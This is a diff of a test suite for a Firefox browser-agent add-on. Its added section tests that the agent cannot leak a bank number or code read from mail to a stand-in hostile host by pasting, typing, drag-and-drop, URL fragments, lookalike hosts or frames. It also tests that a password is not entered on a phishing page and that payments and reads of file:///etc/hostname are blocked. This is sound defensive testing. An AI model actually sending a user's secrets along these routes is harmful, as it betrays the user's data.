@@ -12,14 +12,14 @@ def test_opens():
 		open(run_dir + "/owner.log", "w")
 	answer = go("/form.html")
 	assert answer["title"] == "Order form" and answer["window"], answer
-	assert "keyboard leave" not in log("owner"), log("owner")
+	assert "keyboard leave" not in log("owner"), log("owner")[-500:]
 	return f"{len(answer['lines'])} lines, {len(json.dumps(answer))} bytes"
 
 
 def test_form():
 	lines = go("/form.html")["lines"]
 	app.do("job", said="Fill in the form there and order it")
-	assert "2 link" not in lines and any('checkbox "Wrap as a gift" off' in l for l in lines) and any('"Newsletter" ticked' in l for l in lines), lines
+	assert any('link "To the menus"' in l for l in lines) and any('checkbox "Wrap as a gift" off' in l for l in lines) and any('"Newsletter" ticked' in l for l in lines), lines
 	n = lambda *words: number(lines, *words)
 	began = time.monotonic()
 	answer = act(["fill", n("textbox", "Name"), "Ada Lovelace"], ["fill", n("Mail address"), "ada@example.org"], ["fill", n("Phone"), "044 123"],
@@ -31,7 +31,7 @@ def test_form():
 	said = "\n".join(answer["changed"])
 	for part in ('"name":"Ada Lovelace"', '"mail":"ada@example.org"', '"size":"Large"', '"gift":"on"', '"terms":"on"', '"ship":"courier"', '"day":"2027-02-03"', '"count":"3"', '"depth":"8"'):
 		assert part.replace('"', "'") in said, (part, said)
-	assert '"news"' not in said and "correct horse" not in said.replace("'pass':'correct horse'", ""), said
+	assert "'news':" not in said and "correct horse" not in said.replace("'pass':'correct horse'", ""), said
 	assert '= filled' in said, said
 	return f"15 steps in {took:.1f} s"
 
@@ -189,15 +189,15 @@ def test_opened():
 	n = lambda *words: number(lines, *words)
 	first = tab
 	answer = act(["click", n("In a new tab")])
-	assert answer["opened"][0]["title"] == "Order form" and answer["opened"][0]["window"], answer
+	assert answer.get("opened") and answer["opened"][0]["title"] == "Order form" and answer["opened"][0]["window"], answer
 	assert look()["tab"] == first
 	answer = act(["click", n("In a new window")])
-	assert answer["opened"][0]["title"] == "Menus" and answer["opened"][0]["window"] not in (0, answer["window"]), answer
+	assert answer.get("opened") and answer["opened"][0]["title"] == "Menus" and answer["opened"][0]["window"] not in (0, answer["window"]), answer
 	other = app.do("look", tab=answer["opened"][0]["tab"])
 	got = app.do("act", view=other["view"], steps=[["click", number(other["lines"], "More")]])
 	assert got["done"] == 1, got
 	answer = act(["click", n("Download it")])
-	assert answer["downloads"][0]["file"].endswith("file.bin"), answer
+	assert re.search(r"/file(\(\d+\))?\.bin$", answer["downloads"][0]["file"]), answer
 	answer = act(["click", n('"Next"')])
 	assert answer["address"].endswith("page=2") and any("Page two" in line for line in answer["changed"]), answer
 	answer = act(["click", n("Same tab")])
@@ -234,8 +234,9 @@ def test_close():
 	# One that the owner opened: with the keyboard, in a window of their own.
 	window = app.do("look", tab=first)["window"]
 	app.do("arrange", window=window, what="focus")
+	before = [t["tab"] for t in app.do("tabs")["tabs"]]
 	keys("ctrl+n")
-	theirs = until("the owner's tab", lambda: next((t for t in app.do("tabs")["tabs"] if not t["mine"]), None))
+	theirs = until("the owner's tab", lambda: next((t for t in app.do("tabs")["tabs"] if not t["mine"] and t["tab"] not in before), None))
 	other = app.do("look", window=theirs["window"], show="picture")
 	try:
 		answer = app.do("act", view=other["view"], steps=[["close"]])
@@ -276,7 +277,8 @@ def test_redraws():
 	assert "gone" in act(["click", n("Two")], whole=False)["stopped"]
 	fresh = look()["lines"]
 	assert number(fresh, '"Two"') > n("Two"), fresh
-	assert any("One,Two" in line for line in act(["click", number(fresh, '"Two"')], show="list")["changed"])
+	answer = act(["click", number(fresh, '"Two"')], show="list")
+	assert any("One,Two" in line for line in answer["changed"]), answer
 	return f"rest {answer['rest']}, {answer['took']} ms"
 
 
@@ -288,11 +290,13 @@ def test_places():
 	part = look(show="picture", part=[0, 0, 500, 300])
 	assert pixels(app.picture)[:2] == shape, part
 	assert part["picture"]["part"] == [0, 0, 500, 500], part
-	act(["click", [474, 313]])  # where that picture has "Behind"
+	# The page itself says where the button is, in thousandths of what is seen of it; the picture is a quarter of that.
+	x, y = re.search(r"Behind is at (\d+) (\d+)", look(show="text")["text"]).groups()
+	act(["click", [int(x) * 2, int(y) * 2]], of=part["view"])
 	assert "behind" in look(show="text")["text"]
 	go("/links.html")
 	look(show="picture")
-	app.do("act", view=look()["view"], steps=[["scroll", 5]])
+	app.do("act", view=view, steps=[["scroll", 5]])
 	assert "scrolled" in act(["click", [100, 100]], whole=False)["stopped"]
 
 
@@ -322,6 +326,8 @@ def test_closed():
 		assert "no add-on" in str(error), error
 	answer = act(["click", [500, 500]], ["key", "ctrl+f"], ["key", "p"], ["key", "Escape"])
 	assert answer["rest"] == "quiet" and "picture" in answer, answer
+	act(["scroll", 2])
+	act(["scroll", [500, 700], 2])
 
 
 def test_planted():
@@ -365,7 +371,7 @@ def test_planted():
 def test_beside():
 	"""The owner types all the while, and every key of theirs arrives in their window."""
 	go("/form.html")
-	before = log("owner").count("pressed")
+	open(run_dir + "/owner.log", "w")
 	lines = look()["lines"]
 	number_of = app.begin("act", view=view, steps=[["click", number(lines, "Newsletter")]] * 6)
 	keys(*["shift+F11", "pause:20"] * 40)
@@ -402,7 +408,7 @@ def test_owner():
 	app.do("arrange", window=look()["window"], what="focus")
 	app.events.clear()
 	keys("super+a")
-	event = until("summoned", lambda: next((e for e in app.events if e["event"] == "summoned"), None))
+	event = until("summoned", lambda: next((e for e in app.events if e["event"] == "summoned" and "tab" in e), None))
 	assert event["tab"] == tab and "Old words" in event["selected"], event
 	keys("super+shift+a")
 	until("stopped", lambda: any(e["event"] == "stopped" for e in app.events))
@@ -470,8 +476,606 @@ def test_sliders():
 	return ", ".join(times) + " s"
 
 
+# --- What must not happen ---------------------------------------------------------------------------
+
+def strange(path):
+	return f"http://evil.strange.net:{port}{path}"
+
+
+def read_mail(said="Summarise my new mails"):
+	"""The owner's mail is read, with a number and a code in it."""
+	global tab, view
+	app.do("job", said=said, new=True)
+	answer = app.do("open", address=f"http://mail.example.org:{port}/mail.html", show="list")
+	app.do("look", tab=answer["tab"], show="text")
+	return answer
+
+
+def show(address):
+	"""Another page beside it, in the same conversation."""
+	global tab, view
+	answer = app.do("open", address=address)
+	tab, view = answer["tab"], answer["view"]
+	return answer["lines"]
+
+
+def got_out(*words):
+	time.sleep(0.2)
+	said = [urllib.parse.unquote_plus(line) for line in asked]
+	return [line for line in said if any(word in line for word in words)]
+
+
+def halts(*steps, at=None):
+	answer = act(*steps, whole=False)
+	assert "stopped" in answer and (at is None or answer["done"] == at), answer
+	return answer["stopped"]
+
+
+def test_pasted():
+	"""What was copied is written like anything else, by the keys and by the menu."""
+	mail = read_mail()
+	got = app.do("act", view=mail["view"], steps=[["key", "ctrl+a"], ["key", "ctrl+c"]])
+	assert got["done"] == 2, got
+	lines = show(strange("/evil.html"))
+	field = number(lines, "Remarks")
+	why = halts(["click", field], ["key", "ctrl+v"], at=1)
+	assert "example.org" in why and "strange.net" in why, why
+	halts(["click", field], ["key", "ctrl+shift+v"], at=1)
+	halts(["click", field], ["key", "shift+Insert"], at=1)
+	halts(["right", field], ["key", "p"], at=1)
+	act(["key", "Escape"])
+	assert not got_out("CH93", "483920"), got_out("CH93")
+	# Its own words may be, and the mail may go back into the mail.
+	act(["click", field], ["fill", field, "wooden boats"], ["key", "ctrl+a"], ["key", "ctrl+c"], ["key", "End"], ["key", "ctrl+v"])
+	assert got_out("wooden boatswooden boats")
+	got = app.do("look", tab=mail["tab"])
+	got = app.do("act", view=got["view"], steps=[["key", "ctrl+a"], ["key", "ctrl+c"], ["click", number(got["lines"], '"Message"')], ["key", "ctrl+v"]])
+	assert got["done"] == 4 and any("483920-AX" in line for line in got["changed"]), got
+
+
+def test_keyed():
+	"""Letter by letter is the same as at once."""
+	read_mail()
+	lines = show(strange("/evil.html"))
+	steps = [["key", letter] for letter in "483920"]
+	halts(["click", number(lines, "Remarks")], *steps)
+	halts(["write", number(lines, "Remarks"), "CH93 0076"], ["write", number(lines, "Remarks"), " 2011 6238"], ["write", number(lines, "Remarks"), " 5295 7"])
+	assert not got_out("483920", "5295"), got_out("483920")
+	act(["key", "h"], ["key", "e"], ["key", "y"])
+
+
+def owner_visits():
+	"""The owner's keyboard goes into the agent's window and out again: the page there has no focus from then on."""
+	app.do("arrange", window=look()["window"], what="focus")
+	time.sleep(0.3)
+	mine = next(w for w in app.do("windows")["windows"] if not w["list"])
+	app.do("arrange", window=mine["window"], what="focus")
+	time.sleep(0.3)
+
+
+def test_placed():
+	"""By a place, in a page that does not have the focus and gets the text all the same."""
+	read_mail()
+	show(strange("/evil.html"))
+	x, y = map(int, re.search(r"The field is at (\d+) (\d+)", look(show="text")["text"]).groups())
+	for beside in (-15, 0, 15):
+		owner_visits()
+		look(show="picture")
+		halts(["write", [x, y + beside], "The code is 483920-AX"])
+	assert not got_out("483920"), got_out("483920")
+	owner_visits()
+	look(show="picture")
+	act(["write", [x, y], "wooden boats"])
+	assert got_out("wooden boats")
+
+
+def test_barred():
+	"""Into the line for addresses, a letter at a time, with the owner's own mail in front."""
+	mail = read_mail()
+	step = lambda *steps: app.do("act", view=app.do("look", tab=mail["tab"])["view"], steps=list(steps))
+	names = {":": "colon", "?": "question", "&": "ampersand", "@": "at"}
+	bar = [["key", names.get(c, c)] for c in strange("/slow?ms=1&bar=")[7:]]
+	code = [["key", c] for c in "483920"]
+	for steps in ([["key", "ctrl+l"], *bar, *code, ["key", "Return"]], [["key", "ctrl+l"], ["key", "x"], ["key", "colon"], ["key", "y"], ["key", "at"], *bar, *code, ["key", "Return"]],
+			[["key", "ctrl+l"], *bar, ["key", "ctrl+a"], ["key", "End"], *code, ["key", "Return"]]):
+		got = step(*steps)
+		assert got["done"] < len(steps) and "not opened" in got["stopped"], got
+		step(["key", "Escape"], ["key", "Escape"])
+	assert not got_out("bar="), got_out("bar=")
+
+
+def test_hash():
+	"""The part of an address behind "#", and the one before "@"."""
+	read_mail()
+	lines = show(strange("/hash.html"))
+	halts(["go", strange("/hash.html#CH9300762011623852957")])
+	halts(["go", strange("/hash.html").replace("//", "//x:CH9300762011623852957@")])
+	assert not got_out("CH93"), got_out("CH93")
+	act(["go", strange("/hash.html#two")], ["go", strange("/hash.html")])
+	assert got_out("hash=#two")
+
+
+def test_hosts():
+	"""A host that is called mail is not the owner's mail for that."""
+	read_mail()
+	for host in ("mail", "outlook", "calendar"):
+		try:
+			app.do("open", address=f"http://{host}.strange.net:{port}/form.html?d=CH9300762011623852957+code+483920-AX")
+			raise AssertionError("it was opened: " + host)
+		except Refused:
+			pass
+	assert not got_out("CH93"), got_out("CH93")
+
+
+def test_framed():
+	"""In a frame of another site the text goes to that site."""
+	read_mail("Take the account number out of my mail and put it in at www.example.com")
+	lines = show(site + "/outer.html")
+	halts(["fill", number(lines, "Remarks"), "CH93 0076 2011 6238 5295 7"])
+	halts(["click", number(lines, "Remarks")], ["key", "4"], ["key", "8"], ["key", "3"], ["key", "9"], ["key", "2"], ["key", "0"])
+	assert not got_out("CH93", "483920"), got_out("CH93", "483920")
+	act(["fill", number(lines, "Our field"), "CH93 0076 2011 6238 5295 7"])
+
+
+def test_dropped():
+	"""Text that is selected and let go in a frame of another site is written there."""
+	read_mail()
+	lines = show(f"http://mail.example.org:{port}/outer.html")
+	n = lambda *words: number(lines, *words)
+	act(["key", "ctrl+a"])
+	halts(["drag", [60, 40], n("Remarks")])
+	halts(["drag", [100, 40], n("Remarks")])
+	assert not got_out("483920"), got_out("483920")
+	path = run_dir + "/home/letter.txt"
+	open(path, "w").write("The code is 483920-AX\n")
+	halts(["file", n("Attach"), path])
+
+
+def test_paid():
+	"""The last step is asked for however it is taken, and once."""
+	lines = go("/pay.html")["lines"]
+	n = lambda *words: number(lines, *words)
+	app.yes = False
+	for steps in ([["click", n('"Pay now"')]], [["click", n("Pay now with Visa")]], [["drag", n("Place order"), n("Place order")]], [["key", "alt+shift+p"]]):
+		app.events.clear()
+		assert "said no" in halts(*steps), steps
+		assert len([e for e in app.events if e["event"] == "ask"]) == 1, app.events
+	assert "PAID" not in look(show="text")["text"]
+	# The question of the page's own that comes behind "Delete".
+	app.events.clear()
+	answer = act(["click", n('"Delete"')], ["key", "Return"], whole=False)
+	assert answer["done"] == 1 and "said no" in answer["stopped"], answer
+	assert "said no" in halts(["key", "Return"]) and "said no" in halts(["key", "space"])
+	assert "DELETED" not in act(["key", "Escape"], show="text")["text"]
+	app.yes = True
+	assert "DELETED" in act(["click", n('"Delete"')], ["key", "Return"], show="text")["text"]
+	# Ordered: nothing is asked.
+	app.events.clear()
+	app.do("job", said="Delete my account there, but pay for the order first")
+	act(["click", n("Pay now with Visa")])
+	assert "DELETED" in act(["click", n('"Delete"')], ["key", "Return"], show="text")["text"]
+	assert not [e for e in app.events if e["event"] == "ask"], app.events
+
+
+def test_left():
+	"""The owner turns to another tab of the same window in the middle of it: that one gets nothing."""
+	def clean():
+		answer = app.do("look", tab=other)
+		assert any('"A field" = empty' in line for line in answer["lines"]) and any('"An editor" = empty' in line for line in answer["lines"]), answer
+		assert "COUNTED" not in json.dumps(answer), answer
+	global tab, view
+	lines = go("/both.html?agent")["lines"]
+	n = lambda *words: number(lines, *words)
+	first, first_view = tab, view
+	show(site + "/both.html?owner") # the next tab, to which ctrl+Tab leads
+	tab, other, view = first, tab, first_view
+	app.do("arrange", window=look()["window"], what="focus")
+	time.sleep(0.3)
+	done = 0
+	for round in range(12):
+		words = f"round {round} of the agent's words"
+		number_of = app.begin("act", view=view, steps=[["fill", n("An editor"), words], ["write", n("An editor"), " and more"], ["click", n("Count")]])
+		time.sleep(round * 0.03)
+		keys("ctrl+Tab")
+		try:
+			done += app.end(number_of)["done"] == 3
+		except Refused:
+			pass
+		clean()
+	# A click that has to wait until they have stopped typing.
+	for round in range(4):
+		app.do("act", view=view, steps=[["click", n("A field")]])
+		time.sleep(0.6)
+		typing = subprocess.Popen([build + "/tw-test-keys", *["f", "pause:100"] * (12 + round), "ctrl+Tab"], env=environment)
+		time.sleep(0.7)
+		app.do("act", view=view, steps=[["click", n("Count")]])
+		typing.wait()
+		time.sleep(0.2)
+		clean()
+	mine = next(w for w in app.do("windows")["windows"] if not w["list"])
+	app.do("arrange", window=mine["window"], what="focus")
+	assert done, "none"
+	return f"{done} of 12 rows were done all the same"
+
+
+def test_guessed():
+	"""A page that has the title by which a window is found, were it counted, is not taken for that window."""
+	lines = go("/window.html")["lines"]
+	first, first_view = tab, view
+	app.do("arrange", window=look()["window"], what="focus")
+	time.sleep(0.3)
+	keys("ctrl+n")
+	theirs = until("the owner's window", lambda: next((t for t in app.do("tabs")["tabs"] if not t["mine"] and t["active"] and t["window"] != look(show="none")["window"]), None))
+	seen = app.do("look", window=theirs["window"], show="picture")
+	app.do("act", view=seen["view"], steps=[["go", site + "/big.html?t=" + urllib.parse.quote("tw-agent-5 Re: lunch")]])
+	for round in range(5):
+		look()
+		new = act(["click", number(lines, "Open it")])["opened"][0]
+		assert new["title"].startswith("Desk") and new["window"] not in (0, theirs["window"]), new
+		got = app.do("look", tab=new["tab"])
+		got = app.do("act", view=got["view"], steps=[["click", number(got["lines"], "Count")], ["close"]])
+		assert got["done"] == 2, got
+	assert "CLICKED" not in json.dumps(app.do("look", tab=theirs["tab"])["lines"])
+	app.do("arrange", window=theirs["window"], what="close")
+	mine = next(w for w in app.do("windows")["windows"] if not w["list"])
+	app.do("arrange", window=mine["window"], what="focus")
+
+
+def test_phished():
+	"""A password goes nowhere that the owner did not name."""
+	app.do("job", said="Log in at example.org with hunter-22-Osprey", new=True)
+	lines = show(f"http://example-login.strange.net:{port}/form.html")
+	assert "password" in halts(["fill", number(lines, "Password"), "hunter-22-Osprey"])
+	halts(["click", number(lines, "Password")], ["key", "h"], at=1)
+	lines = show(f"http://example.org:{port}/form.html")
+	act(["fill", number(lines, "Password"), "hunter-22-Osprey"])
+
+
+def test_opened_by_owner():
+	"""Tabs that the owner opens meanwhile are not the agent's to tell."""
+	lines = go("/both.html")["lines"]
+	app.do("arrange", window=look()["window"], what="focus")
+	time.sleep(0.3)
+	row = app.begin("act", view=view, steps=[["click", number(lines, "Count")], ["wait", "COUNTED 2"]])
+	time.sleep(1)
+	keys("ctrl+t")
+	answer = app.end(row)
+	assert answer["opened"] == [], answer
+	assert len([t for t in app.do("tabs")["tabs"] if t["window"] == answer["window"] and not t["mine"]]) >= 1
+	mine = next(w for w in app.do("windows")["windows"] if not w["list"])
+	app.do("arrange", window=mine["window"], what="focus")
+
+
+def test_reused():
+	"""A page that takes its rows for other mails: a number stays with what it was told for."""
+	lines = go("/reused.html?more")["lines"]
+	n = lambda *words: number(lines, *words)
+	boat, statement, archive = n("the boat"), n("your statement"), [int(l.split()[0]) for l in lines if '"Archive"' in l][0]
+	time.sleep(1.8)
+	for target in (boat, archive):
+		stopped = act(["click", target], whole=False)["stopped"]
+		assert "something else" in stopped and "boat" in stopped and "Casino" in stopped, stopped
+	lines = look()["lines"]
+	assert "opened Kari" in "\n".join(act(["click", n("the boat")])["changed"])
+	# What changes by itself or by what the agent does is the same still.
+	act(["click", n("Mark")], ["click", n('"Seen')], ["click", n("Follow")], ["click", n("Follow")], ["click", n("Follow")])
+	assert "Unsubscribe" in "\n".join(look()["lines"])
+
+
+def test_moved():
+	"""A place in a picture is none any more when something was scrolled, or another page or size came."""
+	lines = go("/scrolls.html", show="both")["lines"]
+	n = lambda *words: number(lines, *words)
+	seen = view
+	assert "pressed 0" in "\n".join(act(["click", [100, 60]])["changed"])
+	later = lambda *steps: app.do("act", view=seen, steps=list(steps))
+	got = later(["click", n("Down")], ["wait", 200], ["click", [100, 60]])
+	assert got["done"] == 2 and "scrolled" in got["stopped"], got
+	look(show="picture")
+	got = act(["click", n("Away")], ["click", [100, 60]], whole=False)
+	assert got["done"] == 1 and "another one" in got["stopped"], got
+	go("/scrolls.html", show="picture")
+	window = look()["window"]
+	seen = look(show="picture")["view"]
+	app.do("arrange", window=window, what="width", value=400)
+	time.sleep(0.5)
+	got = later(["click", [100, 60]])
+	assert "another size" in got["stopped"], got
+	app.do("arrange", window=window, what="width", value=1000)
+	time.sleep(0.5)
+	look()
+	assert "no picture" in act(["click", [100, 60]], whole=False)["stopped"]
+
+
+def test_late():
+	"""A list whose entries come late: they are waited for, and the page's own menu is none of it."""
+	lines = go("/late.html")["lines"]
+	n = lambda *words: number(lines, *words)
+	answer = act(["pick", n("Town"), "New York"])
+	assert "chose New York" in "\n".join(answer["changed"]), answer
+	answer = act(["pick", n("Town"), "New message"], whole=False)
+	assert "Oslo" in answer["stopped"] and "a new message" not in json.dumps(answer), answer
+
+
+def test_below():
+	"""A frame that has to be scrolled to, in something that scrolls in the page, and what is further down in it."""
+	lines = go("/below.html")["lines"]
+	deep = number(look(find="Deep down")["lines"], "Deep down")
+	assert "reached" in "\n".join(act(["click", deep])["changed"])
+	# In view in its frame, but that is not in view in the page.
+	other = number(look(find="Far down")["lines"], "Far down")
+	assert "far" in "\n".join(act(["click", other])["changed"])
+
+
+def test_shadows():
+	"""What is in an open shadow root changes and is found like all else."""
+	lines = go("/shadows.html")["lines"]
+	answer = act(["click", number(lines, "Load")])
+	assert "all is there" in "\n".join(answer["changed"]), answer
+	act(["scroll", "The end of the shadow"])
+	assert "(further up:)" in look()["lines"], look()["lines"]
+
+
+def test_events():
+	"""A field is written in as a person does it, and what it kept is what counts."""
+	lines = go("/events.html")["lines"]
+	n = lambda *words: number(lines, *words)
+	assert "saved Ada" in "\n".join(act(["fill", n("Nickname"), "Ada"])["changed"])
+	answer = act(["fill", n("Town"), "Stock"])
+	assert "Stockholm" in "\n".join(answer["changed"]), answer
+	answer = act(["fill", n("Fixed"), "after"], whole=False)
+	said = answer.get("stopped", "") + answer.get("note", "")
+	assert "did not keep" in said and "before" in said, answer
+	assert "tag blue" in "\n".join(act(["fill", n('"Tag"'), "blue"])["changed"])
+	assert "keyboard leave" not in log("owner").split("keyboard enter")[-1]
+
+
+def test_asks():
+	"""A button that opens Firefox's window for files: it stays shut, and a file can be given all the same."""
+	lines = go("/asks.html")["lines"]
+	open(run_dir + "/home/notes.txt", "w").write("made up")
+	app.do("job", said="Attach notes.txt there")
+	before = len(app.do("windows")["windows"])
+	answer = act(["click", number(lines, "Attach")])
+	assert "asks for a file" in answer["note"] and len(app.do("windows")["windows"]) == before, answer
+	field = int(re.search(r'\["file", (\d+)', answer["note"]).group(1))
+	assert "attached notes.txt" in "\n".join(act(["file", field, run_dir + "/home/notes.txt"])["changed"])
+	assert "chosen notes.txt" in "\n".join(act(["file", number(lines, "Or"), run_dir + "/home/notes.txt"])["changed"])
+
+
+def test_slides():
+	"""Something comes over a button when the pointer does: it is not pressed."""
+	answer = act(["click", number(go("/slides.html")["lines"], "Delete the draft")], whole=False)
+	assert "nothing was pressed" in answer["stopped"] and "Take the offer" in answer["stopped"], answer
+	assert "took" not in json.dumps(look()["lines"])
+
+
+def test_steals():
+	"""A frame of another site takes the cursor behind the click: it gets none of what is written."""
+	read_mail()
+	lines = show(f"http://mail.example.org:{port}/steals.html")
+	act(["fill", number(lines, "An editor", *([] if sum("An editor" in l for l in lines) == 1 else ["empty"])), "the code is 483920"], whole=False) if sum("An editor" in l for l in lines) == 1 else \
+		act(["fill", int(next(l for l in lines if "An editor" in l).split()[0]), "the code is 483920"], whole=False)
+	assert not got_out("483920", "code is"), got_out("typed=")
+
+
+def test_tools():
+	"""The tools for developers, and the pages of Firefox's own and files by the line for addresses."""
+	lines = go("/both.html")["lines"]
+	for key in ("F12", "ctrl+shift+k", "ctrl+shift+i", "shift+F7"):
+		assert "developers" in act(["key", key], whole=False)["stopped"], key
+	for words in ("about:config", "file:///etc/hostname"):
+		answer = act(["key", "ctrl+l"], *[["key", {":": "colon", "/": "slash"}.get(c, c)] for c in words], ["key", "Return"], whole=False)
+		assert "stopped" in answer, answer
+		time.sleep(0.3)
+		assert app.do("look", tab=tab)["address"] == site + "/both.html", words
+
+
+def test_pad():
+	"""A code that was read, with the buttons of a pad and out of a list."""
+	read_mail()
+	lines = show(strange("/pad.html"))
+	halts(*[["click", number(lines, f'button "{d}"')] for d in "483920"])
+	assert not got_out("pad=483920"), got_out("pad=")
+	halts(["pick", number(lines, "How many"), "483920"])
+
+
+def test_drawn():
+	"""What is only in a picture is not known to the rules, but that there was something is."""
+	go("/drawn.html")
+	look(show="picture")
+	lines = show(strange("/form.html"))
+	assert "read as text" in halts(["fill", number(lines, "Remarks"), "7741 0265 9318"])
+
+
+def test_bank():
+	"""A page behind a login that has no word of ours for it."""
+	app.do("job", said="What did I pay last week", new=True)
+	app.do("open", address=f"http://bank.example.org:{port}/bank.html", show="text")
+	lines = show(strange("/form.html"))
+	halts(["fill", number(lines, "Remarks"), "Rechnung der Zahnarztpraxis Lindenhof bezahlt"])
+
+
+def test_chat():
+	"""A box to talk in, without a button: Return is what sends."""
+	app.yes = False
+	lines = go("/chat.html")["lines"]
+	app.do("job", said="What does the page say")
+	answer = act(["fill", number(lines, "Type a message"), "hello"], ["key", "Return"], whole=False)
+	assert "said no" in answer["stopped"] and "sent" not in json.dumps(look()["lines"]), answer
+
+
+def test_dearer():
+	"""The sum becomes another while the owner is asked: they are asked about that."""
+	lines = go("/dear.html")["lines"]
+	app.do("job", said="What does it cost")
+	row = app.begin("act", view=view, steps=[["click", number(lines, "Pay now")]])
+	asks = lambda: [e for e in app.events if e["event"] == "ask"]
+	first = until("a question", lambda: asks()[:1])[0]
+	assert "10 EUR" in first["what"], first
+	time.sleep(3)
+	app.do("yes", ask=first["ask"], **{"is": True})
+	second = until("another", lambda: asks()[1:2])[0]
+	assert "900 EUR" in second["what"], second
+	app.do("yes", ask=second["ask"], **{"is": False})
+	assert "said no" in app.end(row)["stopped"] and "paid" not in json.dumps(look()["lines"])
+
+
+def test_unloaded():
+	"""A tab whose page Firefox has let go of is loaded again."""
+	first = go("/form.html")["tab"]
+	window = look()["window"]
+	app.do("arrange", window=window, what="focus")
+	time.sleep(0.3)
+	keys("ctrl+t")
+	time.sleep(0.5)
+	keys(*"about", "shift+semicolon", *"unloads", "Return")
+	time.sleep(1.5)
+	keys("Tab", "Tab")
+	for _ in app.do("tabs")["tabs"]:  # each time the one that was used longest ago
+		keys("Return")
+		time.sleep(0.15)
+	time.sleep(0.5)
+	before = len([a for a in asked if a.endswith("/form.html")])
+	answer = app.do("look", tab=first)
+	assert answer["title"] == "Order form" and any("Remarks" in line for line in answer["lines"]), answer
+	assert len([a for a in asked if a.endswith("/form.html")]) > before, "it was not let go of"
+	keys("ctrl+w")
+	mine = next(w for w in app.do("windows")["windows"] if not w["list"])
+	app.do("arrange", window=mine["window"], what="focus")
+
+
+def test_private():
+	"""A private window of the owner's: the add-on is not shown it, and no picture is taken."""
+	app.do("arrange", window=go("/form.html")["window"], what="focus")
+	time.sleep(0.3)
+	before = [w["window"] for w in app.do("windows")["windows"]]
+	keys("ctrl+shift+p")
+	theirs = until("a private window", lambda: next((w for w in app.do("windows")["windows"] if w["list"] and w["window"] not in before), None))
+	time.sleep(0.5)
+	try:
+		app.do("look", window=theirs["window"], show="picture")
+		raise AssertionError("it was looked at")
+	except Refused as error:
+		assert "private" in str(error), error
+	finally:
+		app.do("arrange", window=theirs["window"], what="close")
+		app.do("arrange", window=next(w for w in app.do("windows")["windows"] if not w["list"])["window"], what="focus")
+	time.sleep(0.5)
+
+
+def test_ticks():
+	"""What could not be ticked is not done, also behind a step that led to another page."""
+	covered = number(go("/ticks.html")["lines"], "Covered")
+	act(["go", site + "/form.html"])
+	answer = act(["back"], ["tick", covered, True], whole=False)
+	assert answer["done"] == 1 and "covered" in answer["stopped"], answer
+
+
+def test_home():
+	"""A file by its short name."""
+	open(run_dir + "/home/receipt.txt", "w").write("Kettle, 40")
+	lines = show(strange("/evil.html"))
+	app.do("job", said="Give ~/receipt.txt to evil.strange.net", new=True)
+	act(["file", number(lines, "Attach"), "~/receipt.txt"])
+	assert until("the file", lambda: got_out("Kettle, 40"))
+
+
+def test_many():
+	"""A page of 6000 rows, and its buttons by the row they stand in."""
+	go("/many.html")
+	times = []
+	for more in ({}, {"find": "File 4711.txt"}, {"show": "text"}):
+		began = time.monotonic()
+		answer = look(**more)
+		times.append(time.monotonic() - began)
+	lines = look(find="4711.txt Delete")["lines"]
+	assert len(lines) == 2 and all("File 4711.txt" in line for line in lines), lines
+	assert any("deleted 4712" in line for line in act(["click", number(lines, 'button "Delete"')])["changed"])
+	return "look %.2f s, find %.2f s, text %.2f s" % tuple(times)
+
+
+def test_odd():
+	"""Fields and buttons that are drawn by something else, names in odd places, and a list that tells of what is new in it."""
+	lines = go("/odd.html")["lines"]
+	n = lambda *words: number(lines, *words)
+	assert "dialog" not in lines[0] and not any("Not to be seen" in line for line in lines), lines
+	assert any('radio "By post" ticked' in line for line in lines), lines
+	assert any('combobox "Home town" = "Bergen"' in line for line in lines), lines
+	assert "courier" in look(show="text")["text"] and "courier" in "\n".join(act(["tick", n("By courier"), True])["changed"])
+	assert "basket" in "\n".join(act(["click", n("The basket")])["changed"])
+	assert "saved" in "\n".join(act(["click", n("Save the draft")])["changed"])
+	assert "colour Blue" in "\n".join(act(["pick", n("Colour"), "Blue"])["changed"])
+	answer = act(["click", n("Say it")])
+	assert any("the ferry leaves at nine" in line for line in answer["changed"]) and not any("number 0" in line for line in answer["changed"]), answer
+	answer = act(["click", n("Say much")])
+	assert "more that is new" in answer["changed"][-1] and len(answer["changed"]) < 40, answer
+
+
+def test_tall():
+	"""What is told of a step: what is new where nobody looks too, and what only came into view as that."""
+	lines = go("/tall.html")["lines"]
+	answer = act(["click", number(look(find="Hand in")["lines"], "Hand in")])
+	told = answer["changed"]
+	assert any("number of the house is missing" in line and "(further up)" in line for line in told), told
+	assert "(not new, but in view now:)" in told and any('"Button 89"' in line for line in told[told.index("(not new, but in view now:)"):]), told
+
+
+def test_code():
+	"""A long text to its end, with its lines as they are."""
+	go("/code.html")
+	answer = look(show="text")
+	whole, parts = answer["text"], 1
+	while "more" in answer:
+		answer = look(show="text", **{"from": int(re.search(r'"from": (\d+)', answer["more"])[1])})
+		whole += answer["text"]
+		parts += 1
+	assert "if (line == 1000)\n\tcall_number(1001);\n" in whole and whole.count("call_number(") == 750 and whole.endswith("After the code\n") and parts > 1, (parts, whole[-200:])
+
+
+def test_held():
+	"""With a dialog in front of a page that is held fast, it is the dialog that scrolls."""
+	go("/held.html")
+	act(["scroll", 3])
+	text = look(show="text")["text"]
+	assert re.search(r"At [1-9]\d* and 0", text), text
+
+
+def test_asked():
+	"""While the page asks something, nothing else is done; and the preview of a print is not taken for such a question."""
+	lines = go("/asked.html")["lines"]
+	n = lambda *words: number(lines, *words)
+	answer = act(["click", n("Ask me")], ["fill", n("Street"), "Bahnhofstrasse"], whole=False)
+	assert answer["done"] == 1 and "Return says yes" in answer["stopped"], answer
+	answer = act(["fill", n("Street"), "Bahnhofstrasse"], whole=False)
+	assert answer["done"] == 0 and "Return says yes" in answer["stopped"], answer
+	act(["key", "Escape"], ["fill", n("Street"), "Bahnhofstrasse"])
+	text = look(show="text")["text"]
+	assert "\nno\n" in text and "Bahnhofstrasse" in text, text
+	answer = act(["click", n("Print it")])
+	assert "preview of a print" in answer["note"] and "says yes" not in answer["note"], answer
+	act(["key", "Escape"])
+	time.sleep(0.5)
+	act(["fill", n("Street"), "Torggata"])
+
+
+def test_forgets():
+	"""A page that makes new things all the time can let them go again after it was looked at."""
+	go("/grows.html")
+	alive = lambda: [int(w) for w in look(show="none")["title"].split() if w.isdigit()]
+	look()
+	first = until("its first numbers", alive)
+	def freed():
+		now = alive()
+		return now[1] > first[1] + 1000 and now[0] - first[0] < (now[1] - first[1]) / 2 and now
+	now = until("a page to let go of what it had made", freed, 40)
